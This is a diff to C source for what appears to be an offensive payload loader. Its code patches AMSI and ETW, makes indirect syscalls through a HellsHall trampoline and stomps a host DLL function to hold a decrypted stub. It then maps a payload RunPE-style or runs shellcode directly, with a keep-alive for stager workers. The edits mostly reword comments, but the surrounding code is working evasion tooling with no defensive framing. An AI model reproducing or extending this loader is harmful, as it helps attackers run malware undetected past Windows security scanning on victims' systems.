@@ -136,8 +136,9 @@ static BOOL Loader_PatchEtw(LOADER_CTX* ctx) {
  * Opsec_PatchAmsi no-ops when amsi.dll is not already mapped.
  *
  * Only fires when Builder marked the payload as AMSI-relevant (managed, or
- * --amsi forced it).  A native payload never patches: the write into amsi.dll's
- * .text is a behavioural signature that buys nothing when nothing is scanned. */
+ * --amsi forced it). Native payloads patch only when --amsi sets the flag;
+ * otherwise the write into amsi.dll's .text would be a behavioural signature
+ * that buys nothing when nothing is scanned. */
 static void Loader_PatchAmsi(LOADER_CTX* ctx) {
     if (ctx->opsecFlags & OPSEC_FLAG_NO_AMSI) return;
     if (!(ctx->opsecFlags & PAYLOAD_FLAG_AMSI_PATCH)) return;
@@ -283,8 +284,8 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
     SetSyscallParams(ctx->dwProtectSsn, ctx->pProtectTrampoline);
     pfnNtProtect_t pNtProtect = (pfnNtProtect_t)HellsHallSyscall;
 
-    /* TRAP: execBuf now points at a function inside the host's .pdata, so it is
-     * function-aligned but NOT page-aligned.  NtProtectVirtualMemory rounds the
+    /* TRAP: execBuf points inside a .pdata function or the first executable
+     * section fallback, so it is function-aligned but NOT page-aligned. NtProtectVirtualMemory rounds the
      * base address down to a page boundary and writes the rounded value back
      * through the pointer — passing &execBuf would silently retarget the
      * decryptor call below to the page base (garbage → crash).  Every protect
@@ -329,9 +330,10 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
 
     custom_memset(execBuf, 0, ctx->mutatedStubSize);
 
-    /* Restore the stomped host before the next loader calls: the payload-host
-     * mapping below uses GetSystemDirectoryW/CreateFileW/Nt* and must not run
-     * while a host function used by those calls is still zeroed and non-exec. */
+    /* Restore the stomped host when a backup exists, before the next loader
+     * calls: the payload-host mapping below uses GetSystemDirectoryW/CreateFileW/Nt*
+     * and must not run while a host function used by those calls is still zeroed
+     * and non-exec. If the backup allocation failed, this block is skipped. */
     if (pOriginalDllBytes && originalDllBytesSize) {
         custom_memcpy(execBuf, pOriginalDllBytes, originalDllBytesSize);
 
@@ -345,7 +347,7 @@ static BOOL Loader_DecryptExec(LOADER_CTX* ctx) {
     }
 
     /* Optional: back the payload with a host DLL image (MEM_IMAGE) instead of
-     * the private RX allocation RunPE would make. Shellcode is unaffected. */
+     * RunPE's private mapping. Shellcode is unaffected. */
     if ((ctx->opsecFlags & OPSEC_FLAG_PAYLOAD_STOMP) &&
         !(ctx->opsecFlags & PAYLOAD_FLAG_IS_SHELLCODE) &&
         ctx->pDecompressedPE &&
@@ -393,7 +395,8 @@ static void Loader_RunPayload(LOADER_CTX* ctx) {
         void (*pShellcode)(void) = (void (*)(void))ctx->pDecompressedPE;
         pShellcode();
 
-        /* RAW keep-alive: park loader thread — do not wipe buffer (stager workers). */
+        /* RAW keep-alive: park loader thread only when Sleep resolves; otherwise
+         * execution falls through to the wipe/free path below. */
         if (ctx->opsecFlags & OPSEC_FLAG_KEEP_ALIVE) {
             typedef VOID (WINAPI *pfnSleep_t)(DWORD);
             pfnSleep_t pSleep = (pfnSleep_t)GetProcAddressH(ctx->hKernel32, g_Hash_Sleep);
